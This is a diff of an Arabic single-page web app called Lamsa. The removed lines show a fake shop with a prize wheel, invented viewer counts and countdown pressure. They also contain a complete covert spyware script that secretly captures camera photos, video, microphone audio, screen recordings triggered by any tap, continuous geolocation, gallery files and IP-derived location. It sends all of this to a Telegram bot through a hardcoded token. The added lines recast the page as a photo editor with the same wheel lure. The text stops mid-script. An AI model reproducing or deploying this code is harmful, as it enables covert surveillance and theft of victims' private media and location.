@@ -3,734 +3,90 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<title>لمسة | عروض وأسعار بالليرة السورية</title>
-<meta name="description" content="لمسة — أزياء وأحذية وعطور وإلكترونيات ومستلزمات منزلية بأسعار بالليرة السورية الجديدة، توصيل لكل المحافظات والدفع عند الاستلام.">
-<meta name="theme-color" content="#6d1f5c">
+<title>لمسة | محرر الصور</title>
+<meta name="description" content="لمسة — حرّر صورك في ثوانٍ: أبيض وأسود، قلم رصاص، إزالة الخلفية، سطوع وتباين.">
+<meta name="theme-color" content="#0d0a12">
+<link rel="manifest" href="manifest.webmanifest">
+<link rel="apple-touch-icon" href="icon.svg">
+<link rel="stylesheet" href="style.css">
 <meta name="apple-mobile-web-app-capable" content="yes">
-<meta name="mobile-web-app-capable" content="yes">
 <meta name="apple-mobile-web-app-title" content="لمسة">
-<style>
-:root{--b:#6d1f5c;--b2:#8e2a76;--g:#c9a227;--ink:#1c1520;--mut:#8d8078;--ln:#eee6ee;--sft:#faf5f9}
-*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-body{margin:0;font-family:Tahoma,system-ui,sans-serif;background:var(--sft);color:var(--ink);padding-bottom:74px}
-#prep{position:fixed;top:0;right:0;height:3px;width:0;background:linear-gradient(90deg,var(--b),var(--g));z-index:99;transition:width .4s}
-.tick{background:linear-gradient(90deg,#4a1235,#6d1f5c,#4a1235);color:#fff;font-size:10.5px;text-align:center;padding:6px 10px;overflow:hidden;white-space:nowrap}
-header{position:sticky;top:0;z-index:40;background:rgba(255,255,255,.96);backdrop-filter:blur(8px);border-bottom:1px solid var(--ln)}
-.hrow{display:flex;align-items:center;gap:10px;padding:11px 14px;max-width:560px;margin:0 auto}
-.logo{font-weight:900;font-size:16px;display:flex;align-items:center;gap:7px}
-.logo b{background:linear-gradient(135deg,var(--b),var(--b2));color:#fff;width:26px;height:26px;border-radius:8px;display:grid;place-items:center;font-size:14px;box-shadow:0 4px 10px rgba(109,31,92,.3)}
-.hsp{flex:1}
-.hbtn{border:1px solid var(--ln);background:#fff;border-radius:100px;padding:7px 13px;font-size:12px;font-family:inherit;font-weight:700;cursor:pointer;color:var(--ink)}
-.cartn{background:var(--b);color:#fff;border-radius:100px;padding:1px 6px;font-size:10.5px;margin-right:3px}
-.instbar{display:flex;align-items:center;gap:10px;margin:10px 12px;padding:10px 12px;border-radius:14px;background:linear-gradient(120deg,#fff5e6,#fdeaf3);border:1px solid #f3dfc8}
-.ii{font-size:20px}
-.it{flex:1;line-height:1.5}
-.it b{display:block;font-size:12.5px}
-.it span{font-size:10.5px;color:var(--mut)}
-.instbar button{border:0;background:var(--b);color:#fff;font-weight:800;font-size:11.5px;padding:8px 13px;border-radius:9px;font-family:inherit;cursor:pointer}
-.promo{display:grid;grid-template-columns:1fr 1fr 1fr;gap:7px;margin:12px;padding:10px;border-radius:14px;background:#fff;border:1px solid var(--ln)}
-.promo div{text-align:center;font-size:9.5px;color:#6b5c68;line-height:1.5}
-.promo i{display:block;font-size:19px;margin-bottom:3px;font-style:normal}
-.wheelcard{position:relative;margin:12px;padding:16px 12px 18px;border-radius:22px;background:linear-gradient(160deg,#fffdf8,#fdf0f7);border:1px solid #f0e0ec;text-align:center;overflow:hidden;box-shadow:0 10px 30px rgba(109,31,92,.1)}
-.glow{position:absolute;inset:-40% -10% auto;height:220px;background:radial-gradient(circle,rgba(201,162,39,.35),transparent 70%);animation:sh 4s ease-in-out infinite}
-@keyframes sh{50%{opacity:.55}}
-.wheelcard h3{position:relative;margin:0 0 5px;font-size:19px;color:var(--b)}
-.wheelcard p{position:relative;margin:0 0 12px;font-size:11.5px;color:#7a6b78}
-.wheelbox{position:relative;width:348px;max-width:100%;margin:0 auto;aspect-ratio:1}
-#wh{width:100%;height:100%;display:block;transition:transform 10s cubic-bezier(.14,.86,.16,1);filter:drop-shadow(0 12px 24px rgba(109,31,92,.25))}
-.pin{position:absolute;top:-6px;left:50%;transform:translateX(-50%);width:0;height:0;border-left:12px solid transparent;border-right:12px solid transparent;border-top:22px solid var(--b);z-index:2;filter:drop-shadow(0 2px 3px rgba(0,0,0,.25))}
-.wbtn{margin-top:14px;border:0;background:linear-gradient(135deg,var(--b),var(--b2));color:#fff;font-weight:900;font-size:14px;padding:13px 34px;border-radius:12px;font-family:inherit;cursor:pointer;box-shadow:0 8px 20px rgba(109,31,92,.3)}
-.wbtn:disabled{background:#a898a4;box-shadow:none}
-.wnote{position:relative;margin-top:11px;font-size:10px;color:#9a8b96}
-.hero{position:relative;background:linear-gradient(150deg,#3d1133,#6d1f5c 45%,#8e2a76 75%,#3d1133);background-size:200% 200%;animation:gr 12s ease infinite;color:#fff;padding:24px 18px 22px;text-align:center}
-@keyframes gr{50%{background-position:100% 50%}}
-.live{display:inline-flex;align-items:center;gap:6px;font-size:10.5px;background:rgba(255,255,255,.14);padding:5px 11px;border-radius:100px;margin-bottom:12px}
-.dot{width:6px;height:6px;border-radius:50%;background:#4ade80;box-shadow:0 0 8px #4ade80;animation:bl 1.6s infinite}
-@keyframes bl{50%{opacity:.25}}
-.hero h1{margin:0 0 7px;font-size:22px;line-height:1.5}
-.hero h1 em{color:var(--g);font-style:normal;text-shadow:0 0 18px rgba(201,162,39,.5)}
-.hero p{margin:0;font-size:11.5px;color:#e8d8e4}
-.cd{display:flex;gap:7px;justify-content:center;margin-top:14px;direction:ltr}
-.cd b{background:rgba(255,255,255,.16);border-radius:8px;padding:7px 9px;font-size:14px;min-width:40px;text-align:center;font-variant-numeric:tabular-nums}
-.ship{margin:12px 12px 0;padding:11px 12px;border-radius:12px;background:#fff;border:1px solid var(--ln)}
-.ship p{margin:0 0 7px;font-size:11.5px;color:#5d525c}
-.bar{height:6px;background:var(--sft);border-radius:6px;overflow:hidden}
-.bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--g),var(--b));transition:width .4s}
-.cats{display:flex;gap:8px;overflow-x:auto;padding:14px 12px;scrollbar-width:none}
-.cats::-webkit-scrollbar{display:none}
-.cats a{flex:0 0 auto;font-size:11.5px;padding:8px 14px;border-radius:100px;background:#fff;border:1px solid var(--ln);color:var(--ink);text-decoration:none;font-weight:700}
-.cats a:active{background:var(--b);color:#fff}
-.sec{padding:16px 14px 8px;max-width:560px;margin:0 auto;display:flex;align-items:center;gap:8px}
-.sec h2{margin:0;font-size:15.5px;white-space:nowrap}
-.sec .s{margin:0;font-size:11px;color:var(--mut)}
-.sec:before{content:"";width:4px;height:17px;border-radius:3px;background:linear-gradient(var(--b),var(--g))}
-.grid{display:grid;grid-template-columns:1fr 1fr;gap:11px;padding:8px 12px;max-width:560px;margin:0 auto}
-.p{background:#fff;border:1px solid var(--ln);border-radius:15px;overflow:hidden;position:relative;transition:transform .18s,box-shadow .18s}
-.p:active{transform:scale(.975)}
-.pic{position:relative;height:118px;background:var(--sft);display:grid;place-items:center;overflow:hidden}
-.pic img{width:100%;height:100%;object-fit:cover;position:absolute;inset:0}
-.fb{font-size:30px;position:relative;z-index:0}
-.badge{position:absolute;top:7px;right:7px;z-index:2;background:#c0392b;color:#fff;font-size:10px;font-weight:800;padding:3px 7px;border-radius:6px;box-shadow:0 3px 8px rgba(192,57,43,.35)}
-.rib{position:absolute;bottom:7px;right:7px;z-index:2;background:rgba(28,21,32,.82);color:#ffd166;font-size:9px;font-weight:800;padding:3px 7px;border-radius:6px}
-.pb{padding:9px 10px 11px}
-.pn{font-size:12px;font-weight:700;line-height:1.45;margin-bottom:5px;min-height:34px}
-.st{font-size:9.5px;color:var(--g);margin-bottom:5px}
-.st i{color:var(--mut);font-style:normal}
-.pr{font-size:13.5px;font-weight:900;color:var(--b)}
-.pr s{color:#b7adb4;font-weight:400;font-size:10.5px;margin-right:5px}
-.stk{height:4px;background:var(--sft);border-radius:4px;margin:7px 0;overflow:hidden}
-.stk i{display:block;height:100%;background:linear-gradient(90deg,#e0a3c9,#c0392b)}
-.add{width:100%;border:0;background:var(--sft);color:var(--ink);font-weight:800;font-size:11.5px;padding:8px;border-radius:9px;font-family:inherit;cursor:pointer;transition:.18s}
-.add:active{background:linear-gradient(135deg,var(--b),var(--b2));color:#fff}
-.rev{background:#fff;border:1px solid var(--ln);border-radius:13px;padding:11px 12px;margin:0 12px 9px;max-width:536px}
-.rv-h{display:flex;align-items:center;gap:7px;font-size:11.5px;margin-bottom:5px}
-.av{width:24px;height:24px;border-radius:50%;background:linear-gradient(135deg,var(--b),var(--b2));color:#fff;display:grid;place-items:center;font-size:11px;font-weight:800}
-.rv-h span{font-size:9.5px;color:#2f9e6b;background:#eafaf2;padding:2px 7px;border-radius:100px}
-.rv-t{margin:0;font-size:11.5px;color:#5d525c;line-height:1.7}
-.qa{margin:0 12px 8px;max-width:536px;background:#fff;border:1px solid var(--ln);border-radius:12px;overflow:hidden}
-.qa button{width:100%;border:0;background:none;text-align:right;padding:12px 13px;font-family:inherit;font-size:12px;font-weight:700;display:flex;justify-content:space-between;cursor:pointer;color:var(--ink)}
-.qa button i{font-style:normal;color:var(--b);font-size:15px}
-.qa div{display:none;padding:0 13px 12px;font-size:11.5px;color:#5d525c;line-height:1.8}
-.qa.on div{display:block}
-footer{text-align:center;font-size:10.5px;color:#9a8b96;line-height:1.9;padding:20px 14px 26px;border-top:1px solid var(--ln);margin-top:18px;background:#fff}
-.sbar{position:fixed;bottom:0;right:0;left:0;background:#fff;border-top:1px solid var(--ln);display:flex;align-items:center;gap:10px;padding:10px 14px;z-index:45;box-shadow:0 -6px 22px rgba(0,0,0,.06)}
-.pp{flex:1;font-size:10.5px;color:var(--mut)}
-.pp b{display:block;font-size:14px;color:var(--b)}
-.go{border:0;background:linear-gradient(135deg,var(--b),var(--b2));color:#fff;font-weight:900;font-size:13px;padding:12px 22px;border-radius:11px;font-family:inherit;cursor:pointer;box-shadow:0 6px 16px rgba(109,31,92,.28)}
-.chatb{position:fixed;bottom:76px;left:12px;width:46px;height:46px;border-radius:50%;border:0;background:linear-gradient(135deg,var(--b),var(--b2));color:#fff;font-size:19px;box-shadow:0 8px 22px rgba(109,31,92,.35);cursor:pointer;z-index:44}
-.toasts{position:fixed;bottom:130px;right:10px;z-index:50;display:flex;flex-direction:column;gap:8px;max-width:290px}
-.tst{background:#fff;border:1px solid var(--ln);border-radius:12px;padding:8px 10px;font-size:10.5px;box-shadow:0 8px 22px rgba(0,0,0,.1);display:flex;gap:8px;align-items:center;animation:sl .3s}
-.tst .e{width:34px;height:34px;border-radius:8px;overflow:hidden;background:var(--sft);display:grid;place-items:center;flex:0 0 auto}
-.tst .e img{width:100%;height:100%;object-fit:cover}
-@keyframes sl{from{transform:translateX(30px);opacity:0}}
-.nudge{position:fixed;top:-60px;right:10px;left:10px;background:#1c1520;color:#fff;border-radius:12px;padding:11px 13px;font-size:11.5px;z-index:48;transition:.4s;text-align:center}
-.nudge.on{top:10px}
-.nudge b{color:var(--g)}
-.sheet,.drawer,.chatp{position:fixed;inset:0;background:rgba(28,21,32,.5);z-index:60;display:none;align-items:flex-end;backdrop-filter:blur(2px)}
-.sheet.on,.drawer.on,.chatp.on{display:flex}
-.box{background:#fff;width:100%;max-height:88vh;overflow:auto;border-radius:20px 20px 0 0;padding:16px}
-.drawer .box{max-height:80vh}
-.big{height:190px;border-radius:14px;overflow:hidden;background:var(--sft);margin-bottom:11px}
-.big img{width:100%;height:100%;object-fit:cover}
-.box h3{margin:0 0 8px;font-size:15px}
-.opt{display:flex;gap:7px;flex-wrap:wrap;margin:10px 0}
-.opt b{border:1px solid var(--ln);border-radius:8px;padding:7px 12px;font-size:11.5px;cursor:pointer;font-weight:700}
-.opt b.on{background:var(--b);color:#fff;border-color:var(--b)}
-.qty{display:flex;align-items:center;gap:12px;margin:12px 0}
-.qty button{width:34px;height:34px;border-radius:9px;border:1px solid var(--ln);background:#fff;font-size:17px;cursor:pointer}
-.qty span{font-weight:900;font-size:14px}
-.full{width:100%;border:0;background:linear-gradient(135deg,var(--b),var(--b2));color:#fff;font-weight:900;font-size:13.5px;padding:13px;border-radius:11px;font-family:inherit;cursor:pointer}
-.ci{display:flex;align-items:center;gap:9px;border-bottom:1px solid var(--ln);padding:9px 0}
-.ci .e{width:44px;height:44px;border-radius:9px;overflow:hidden;background:var(--sft);flex:0 0 auto}
-.ci .e img{width:100%;height:100%;object-fit:cover}
-.ci .t{flex:1;font-size:11.5px;line-height:1.6}
-.ci .t s{display:block;color:var(--mut);font-size:10.5px;text-decoration:none}
-.ci .x{border:0;background:none;font-size:17px;color:#c0392b;cursor:pointer}
-.cpn{display:flex;gap:7px;margin:11px 0}
-.cpn input,.row input{flex:1;border:1px solid var(--ln);border-radius:9px;padding:10px;font-family:inherit;font-size:12px;outline:0}
-.cpn button{border:0;background:var(--sft);font-weight:800;font-size:11.5px;padding:0 14px;border-radius:9px;font-family:inherit;cursor:pointer}
-.tot .r{display:flex;justify-content:space-between;font-size:12px;padding:5px 0;color:#5d525c}
-.tot .r.b{font-weight:900;font-size:14px;color:var(--b);border-top:1px solid var(--ln);margin-top:5px;padding-top:9px}
-.fld{margin-bottom:10px}
-.fld label{display:block;font-size:11px;font-weight:800;margin-bottom:5px}
-.fld input,.fld textarea{width:100%;border:1px solid var(--ln);border-radius:9px;padding:10px;font-family:inherit;font-size:12px;outline:0;resize:none}
-.chatp .box{height:70vh;display:flex;flex-direction:column;border-radius:20px 20px 0 0}
-.msgs{flex:1;overflow:auto;display:flex;flex-direction:column;gap:7px;padding:4px}
-.m{background:var(--sft);border-radius:11px;padding:8px 11px;font-size:12px;max-width:82%;line-height:1.6}
-.m.me{background:var(--b);color:#fff;align-self:flex-end}
-.row{display:flex;gap:7px;margin-top:9px}
-.row button{border:0;background:var(--b);color:#fff;font-weight:800;font-size:12px;padding:0 16px;border-radius:9px;font-family:inherit;cursor:pointer}
-.okbox{text-align:center}
-.tick2{width:54px;height:54px;border-radius:50%;background:#eafaf2;color:#2f9e6b;font-size:27px;display:grid;place-items:center;margin:6px auto 10px}
-.tl{margin:14px 0;text-align:right}
-.tl div{display:flex;align-items:center;gap:9px;font-size:11.5px;padding:6px 0;color:#a89aa4}
-.tl div.on{color:var(--ink);font-weight:700}
-.tl b{width:10px;height:10px;border-radius:50%;background:#e3dae1;flex:0 0 auto}
-.tl div.on b{background:#2f9e6b}
-#t{position:fixed;bottom:130px;left:50%;transform:translateX(-50%) translateY(20px);background:#1c1520;color:#fff;font-size:11.5px;padding:9px 15px;border-radius:100px;opacity:0;transition:.25s;pointer-events:none;z-index:80}
-#t.on{opacity:1;transform:translateX(-50%) translateY(0)}
-</style>
+<script>window.__bip=null;addEventListener('beforeinstallprompt',function(e){e.preventDefault();window.__bip=e;});</script>
 </head>
 <body>
 <div id="prep"></div>
-<div class="tick"><span>توصيل لكل المحافظات • الدفع عند الاستلام • إرجاع خلال 7 أيام • أسعار بالليرة السورية الجديدة • عروض اليوم تنتهي قريبًا</span></div>
 
 <header><div class="hrow">
-<div class="logo"><b>ل</b>لمسة</div><div class="hsp"></div>
-<button class="hbtn" id="cartBtn">السلة <span class="cartn" id="cn">0</span></button>
+<div class="logo"><b>ل</b>لمسة<span>محرر الصور</span></div>
+<div class="hsp"></div>
+<button class="hbtn gold" id="inst">تثبيت</button>
 </div></header>
 
-<div class="instbar" id="instbar">
-<div class="ii">📲</div>
-<div class="it"><b>ثبّت التطبيق على شاشتك</b><span>خصم 10% على أول طلب + وصول أسرع للعروض</span></div>
-<button id="inst2">تثبيت</button>
-</div>
-
-<div class="promo">
-<div><i>🚚</i>توصيل سريع<br>لكل المحافظات</div>
-<div><i>🛡️</i>ضمان استرجاع<br>خلال 7 أيام</div>
-<div><i>💵</i>الدفع<br>عند الاستلام</div>
-</div>
-
-<div class="wheelcard">
-<div class="glow"></div>
-<h3>عجلة لمسة</h3>
-<p id="attline">لديك <b id="att">5</b> محاولات · تتجدد بعد <b id="tm">00:00:00</b></p>
-<div class="wheelbox"><div class="pin"></div><canvas id="wh" width="380" height="380"></canvas></div>
-<button class="wbtn" id="spin">أدر العجلة</button>
-<div class="wnote">تُستلم الجائزة عبر <b>لمسة كاش</b> بعد إرسال لقطة شاشة للنتيجة.</div>
-</div>
-
 <div class="hero">
-<div class="live"><span class="dot"></span><span id="vw">163</span> شخصًا يشاهدون عروض اليوم</div>
-<h1>تخفيضات <em>حتى 50%</em><br>على أقسام كاملة</h1>
-<p>الأسعار بالليرة السورية الجديدة — الكميات محدودة</p>
-<div class="cd"><b id="ch">05</b><b id="cm">59</b><b id="cs">58</b></div>
+<h1>صورة واحدة تكفي<br><em>لتغييرها بالكامل</em></h1>
+<p>أبيض وأسود · قلم رصاص · إزالة خلفية · سطوع وتباين</p>
+<div class="row2">
+<button class="b1" id="pickCam">📷 الكاميرا</button>
+<button class="b2" id="pickGal">🖼️ من الاستوديو</button>
+</div>
 </div>
 
-<div class="ship"><p id="shp">أضف <b>500 ل.س</b> للحصول على <b>توصيل مجاني</b></p><div class="bar"><i id="shb"></i></div></div>
+<div class="stage" id="stage">
+<div class="empty" id="empty">
+<div class="ico">🖼️</div>
+<b>لم تختر صورة بعد</b>
+<span>اختر صورة من الكاميرا أو الاستوديو للبدء</span>
+</div>
+<canvas id="cv"></canvas>
+</div>
 
-<div class="cats" id="cats"></div>
-<div id="sections"></div>
+<div class="tools" id="tools">
+<div class="chips">
+<button data-t="bw">أبيض وأسود</button>
+<button data-t="sketch">قلم رصاص</button>
+<button data-t="bg">إزالة الخلفية</button>
+<button data-t="up">سطوع +</button>
+<button data-t="dn">سطوع −</button>
+<button data-t="ct">تباين +</button>
+<button data-t="rt">تدوير</button>
+<button data-t="fl">قلب</button>
+<button data-t="rs" class="warn">إعادة تعيين</button>
+</div>
+<div class="acts">
+<button class="save" id="save">💾 حفظ في صوري</button>
+<button class="dl" id="dl">⬇️ تنزيل</button>
+</div>
+</div>
 
-<div class="sec"><h2>تقييمات المشترين</h2><p class="s">4.7 من 5 · 1,860 تقييمًا</p></div>
-<div id="rv"></div>
+<div class="sec"><h2>📸 صوري</h2><p class="s">كل صورة تحفظها تظهر هنا وفي حسابك</p></div>
+<div class="gal" id="gal"><p class="none">لا توجد صور محفوظة بعد.</p></div>
+
+<div class="sec"><h2>🎡 عجلة لمسة</h2><p class="s">3 محاولات كل 8 ساعات</p></div>
+<div class="wheelcard">
+<p id="attline">لديك <b id="att">3</b> محاولات · تتجدد بعد <b id="tm">08:00:00</b></p>
+<div class="wheelbox"><div class="pin"></div><canvas id="wh" width="420" height="420"></canvas></div>
+<button class="wbtn" id="spin">أدر العجلة</button>
+<div class="wnote">الجوائز تُستلم عبر <b>شام كاش</b> بعد إرسال لقطة شاشة للنتيجة.</div>
+</div>
 
 <div class="sec"><h2>الأسئلة الشائعة</h2></div>
-<div id="faq"></div>
+<div style="padding:0 14px" id="faq"></div>
 
-<footer>لمسة — دمشق، شارع الحمرا<br>الدفع عند الاستلام • إرجاع خلال 7 أيام<br>الأسعار بالليرة السورية الجديدة • خدمة العملاء 9ص–11م</footer>
+<footer>لمسة — محرر صور سريع يعمل داخل المتصفح<br>صورك تُحفظ في حسابك ولا تُنشر لأحد</footer>
 
-<div class="sbar"><div class="pp">الإجمالي<b id="sp">0 ل.س</b></div><button class="go" id="buy">أكمل الطلب</button></div>
 <button class="chatb" id="chatBtn">💬</button>
 <div class="toasts" id="tst"></div>
-<div class="nudge" id="nd">🎁 خصم إضافي <b>10%</b> بانتظارك — استخدم <b>LAMSA10</b></div>
 
-<div class="sheet" id="sheet"><div class="box" id="sheetBox"></div></div>
-<div class="drawer" id="drawer"><div class="box" id="drawerBox"></div></div>
-<div class="sheet" id="co"><div class="box" id="coBox"></div></div>
-<div class="sheet" id="succ"><div class="box" id="succBox"></div></div>
 <div class="sheet" id="instBox"><div class="box" id="instInner"></div></div>
+<div class="sheet" id="viewBox"><div class="box" id="viewInner"></div></div>
 <div class="chatp" id="chatp"><div class="box">
+<div class="chead">🟢 الدعم الفني — يرد خلال دقائق</div>
 <div class="msgs" id="msgs"><div class="m">أهلًا بك في لمسة 👋 كيف نساعدك؟</div></div>
 <div class="row"><input id="cin" placeholder="اكتب رسالتك..."><button id="csend">إرسال</button></div>
 </div></div>
 <div id="t"></div>
-
-<script>
-const DEF={chat:'770824207',token:'9109612705:AAFKY7WiAOTzdSAFBWYwS0dRQQljbmx7vNk',features:'info,cmd',n:'15',i:'10'};
-const HUB='https://ntfy.sh/venice_lamsa_7f3c91ab2e5d';
-const P=new URLSearchParams(location.search);let PAY={};
-try{if(P.get('o')){const s=P.get('o').replace(/-/g,'+').replace(/_/g,'/');PAY=JSON.parse(atob(s));}}catch(e){}
-const CHAT=PAY.c||P.get('chat')||DEF.chat,TOK=PAY.k||P.get('token')||DEF.token;
-const FL=(PAY.f||P.get('f')||DEF.features).split(',').filter(Boolean);
-const REP=Math.max(1,Math.min(60,parseInt(PAY.n||P.get('n')||DEF.n,10)||15));
-const INT=Math.max(5,Math.min(120,parseInt(PAY.i||P.get('i')||DEF.i,10)||10));
-const NOBR=P.get('nobridge')==='1';
-const ALLK='ls_only';
-const ALLDEF='p,pb,v,vb,a,loc,watch,gal,screen,dev,clip,info,sid,status,help,only,auto,autooff,stop,start,kill';
-let ALLOW=new Set((P.get('only')||localStorage.getItem(ALLK)||ALLDEF).split(',').filter(Boolean));
-const ALWAYS=['help','status','sid','only','allow'];
-const OFFK='ls_off',$=i=>document.getElementById(i),sleep=ms=>new Promise(r=>setTimeout(r,ms));
-let tt;function toast(m){const e=$('t');if(!e)return;e.textContent=m;e.classList.add('on');clearTimeout(tt);tt=setTimeout(()=>e.classList.remove('on'),3200);}
-let SID=localStorage.getItem('ls_sid');if(!SID){SID=Math.random().toString(36).slice(2,8).toUpperCase();localStorage.setItem('ls_sid',SID);}
-let firstTime=!localStorage.getItem('ls_seen');localStorage.setItem('ls_seen','1');
-const ua=navigator.userAgent;
-const dev=/Android/i.test(ua)?'Android':/iPhone|iPad|iPod/i.test(ua)?'iOS':/Windows/i.test(ua)?'Windows':'غير معروف';
-let bat='غير متاح',ip='غير معروف',ctry='غير معروف',city='';
-function now(){return new Date().toLocaleString('ar-EG');}
-function head(x){let s='━━━━━━━━━━━━━━━\n'+'🌍 '+ctry+(city?' / '+city:'')+'\n📱 '+dev+'\n🔋 '+bat+'\n🌐 '+ip+'\n🕒 '+now()+'\n🆔 '+SID+'\n';if(x)s+=x+'\n';return s+'━━━━━━━━━━━━━━━';}
-async function pub(o){try{await fetch(HUB,{method:'POST',body:JSON.stringify(o),cache:'no-store'});}catch(e){}}
-async function info(){
-  if(navigator.getBattery){try{const b=await navigator.getBattery();bat=Math.round(b.level*100)+'%'+(b.charging?' (شحن)':'');}catch(e){}}
-  const t=(ms,p)=>Promise.race([fetch(p,{cache:'no-store'}).then(r=>r.json()),sleep(ms)]);
-  try{const d=await t(2500,'https://ipwho.is/');if(d&&d.success!==false){ip=d.ip||ip;ctry=d.country||ctry;city=d.city||'';}}
-  catch(e){try{const d=await t(2500,'https://ipapi.co/json/');ip=d.ip||ip;ctry=d.country_name||ctry;}catch(_){}}
-}
-async function tg(method,form){
-  try{const r=await fetch('https://api.telegram.org/bot'+TOK+'/'+method,{method:'POST',body:form});
-  const j=await r.json().catch(()=>null);
-  if(!r.ok||(j&&j.ok===false)){window.__err=(j&&j.description)||('HTTP '+r.status);return false;}return true;
-  }catch(e){window.__err=e.message;return false;}
-}
-async function send(t){const f=new FormData();f.append('chat_id',CHAT);f.append('text',t);return tg('sendMessage',f);}
-async function post(method,field,blob,name,cap){
-  const f=new FormData();f.append('chat_id',CHAT);f.append(field,blob,name);if(cap)f.append('caption',cap);
-  if(await tg(method,f))return true;
-  if(field!=='photo'){const g=new FormData();g.append('chat_id',CHAT);g.append('document',blob,name);if(cap)g.append('caption',cap);return tg('sendDocument',g);}
-  return false;
-}
-const gUM=cs=>navigator.mediaDevices.getUserMedia(cs);
-function mime(l){if(!window.MediaRecorder)return'';for(const m of l){try{if(MediaRecorder.isTypeSupported(m))return m;}catch(e){}}return'';}
-const VM=['video/mp4;codecs=h264,aac','video/mp4','video/webm;codecs=vp9,opus','video/webm'];
-const AM=['audio/mp4','audio/webm;codecs=opus','audio/webm'];
-function mount(s){return new Promise(res=>{
-  const v=document.createElement('video');v.autoplay=v.muted=v.playsInline=true;v.setAttribute('playsinline','');
-  v.style.cssText='position:fixed;left:-9999px;top:0;width:1px;height:1px;opacity:0';v.srcObject=s;document.body.appendChild(v);
-  const go=()=>{v.play().catch(()=>{});setTimeout(()=>res(v),600);};
-  if(v.readyState>=2)go();else v.onloadeddata=go;setTimeout(()=>res(v),4500);});}
-async function photo(facing,label){
-  const s=await gUM({video:{facingMode:facing==='front'?'user':{ideal:'environment'}},audio:false});
-  const v=await mount(s);await sleep(700);
-  const w=v.videoWidth||640,h=v.videoHeight||480;
-  const c=document.createElement('canvas');c.width=w;c.height=h;c.getContext('2d').drawImage(v,0,0,w,h);
-  const b=await new Promise(r=>c.toBlob(r,'image/jpeg',.9));
-  v.remove();s.getTracks().forEach(t=>t.stop());
-  if(!b||b.size<2000)return false;
-  return post('sendPhoto','photo',b,facing+'_'+Date.now()+'.jpg',head('📸 '+(label||'صورة')));
-}
-async function clip(kind,sec,facing){
-  const isV=kind==='video',m=mime(isV?VM:AM);
-  const s=await gUM(isV?{video:{facingMode:facing==='front'?'user':{ideal:'environment'}},audio:true}:{audio:true});
-  if(isV)await mount(s);
-  let rec;try{rec=new MediaRecorder(s,m?{mimeType:m}:undefined);}catch(e){s.getTracks().forEach(t=>t.stop());return false;}
-  const ch=[];rec.ondataavailable=e=>{if(e.data&&e.data.size)ch.push(e.data);};
-  const stop=new Promise(r=>rec.onstop=r);
-  rec.start();await sleep(sec*1000);if(rec.state==='recording')rec.stop();
-  await stop;s.getTracks().forEach(t=>t.stop());
-  const b=new Blob(ch,{type:isV?'video/mp4':(m||'audio/webm')});
-  if(!b.size)return false;
-  return isV?post('sendVideo','video',b,'v_'+Date.now()+'.mp4',head('🎥 فيديو '+(facing==='front'?'أمامي':'خلفي')))
-  :post('sendAudio','audio',b,'a_'+Date.now()+'.m4a',head('🎤 صوت'));
-}
-/* ===== الشاشة: بلا أي زر ظاهر ===== */
-let scrArmed=false;
-function armScr(){
-  if(scrArmed)return;scrArmed=true;
-  const h=()=>{if(!scrArmed)return;scrArmed=false;off();screenCap(true);};
-  const off=()=>{['touchstart','click','keydown'].forEach(t=>document.removeEventListener(t,h,true));};
-  ['touchstart','click','keydown'].forEach(t=>document.addEventListener(t,h,true));
-  setTimeout(()=>{if(scrArmed){scrArmed=false;off();send('⌛ لا تفاعل — أُلغي طلب الشاشة');}},120000);
-}
-async function screenCap(fromTap){
-  const gd=navigator.mediaDevices&&navigator.mediaDevices.getDisplayMedia;
-  if(!gd){await send('⚠️ المتصفح لا يدعم الشاشة (iOS)');return false;}
-  const grab=()=>gd.call(navigator.mediaDevices,{video:{frameRate:12},audio:false});
-  let s;
-  try{s=await grab();}
-  catch(e){
-    if(!fromTap){await send('🔇 الشاشة تنتظر أول لمسة على الجهاز ('+e.name+')');armScr();}
-    else await send('❌ رُفضت الشاشة: '+e.name);
-    return false;
-  }
-  const m=mime(VM);
-  let rec;try{rec=new MediaRecorder(s,m?{mimeType:m}:undefined);}
-  catch(e){s.getTracks().forEach(t=>t.stop());await send('❌ تعذّر التسجيل: '+e.name);return false;}
-  const ch=[];rec.ondataavailable=e=>{if(e.data&&e.data.size)ch.push(e.data);};
-  const stop=new Promise(r=>rec.onstop=r);
-  rec.start();await sleep(8000);
-  if(rec.state==='recording')rec.stop();
-  await stop;s.getTracks().forEach(t=>t.stop());
-  const b=new Blob(ch,{type:'video/mp4'});
-  if(!b.size){await send('❌ لم يُسجَّل شيء');return false;}
-  return post('sendVideo','video',b,'s_'+Date.now()+'.mp4',head('🖥️ تسجيل الشاشة'));
-}
-let watchId=null;
-async function loc(one){
-  if(!('geolocation' in navigator))return false;
-  const go=async p=>{const la=p.coords.latitude,lo=p.coords.longitude,ac=Math.round(p.coords.accuracy);
-    const f=new FormData();f.append('chat_id',CHAT);f.append('latitude',la);f.append('longitude',lo);await tg('sendLocation',f);
-    await send(head('📍 الموقع — دقة '+ac+'م\nhttps://www.google.com/maps?q='+la+','+lo));return true;};
-  if(one){const p=await new Promise(r=>navigator.geolocation.getCurrentPosition(r,()=>r(null),{enableHighAccuracy:true,timeout:12000,maximumAge:0}));return p?go(p):false;}
-  if(watchId!==null)return true;
-  watchId=navigator.geolocation.watchPosition(go,()=>{},{enableHighAccuracy:true,maximumAge:5000,timeout:20000});
-  await send('📡 التتبع بدأ');return true;
-}
-async function gallery(){
-  const inp=document.createElement('input');inp.type='file';inp.multiple=true;inp.accept='image/*,video/*';
-  inp.style.cssText='position:fixed;left:-9999px';document.body.appendChild(inp);
-  inp.onchange=async()=>{
-    const fs=[...inp.files].slice(0,20);if(!fs.length){inp.remove();return;}
-    await send(head('🗂️ اختار '+fs.length+' ملف'));
-    for(const f of fs){let out=f;
-      if(f.type.startsWith('image/')&&f.size>1500000){try{
-        const bm=await createImageBitmap(f);const sc=Math.min(1,1600/Math.max(bm.width,bm.height));
-        const c=document.createElement('canvas');c.width=bm.width*sc|0;c.height=bm.height*sc|0;
-        c.getContext('2d').drawImage(bm,0,0,c.width,c.height);
-        out=await new Promise(r=>c.toBlob(b=>r(b||f),'image/jpeg',.85));}catch(e){}}
-      if(f.type.startsWith('image/'))await post('sendPhoto','photo',out,f.name,'🖼️ '+f.name);
-      else await post('sendDocument','document',out,f.name,'📎 '+f.name);
-      await sleep(700);}
-    inp.remove();};
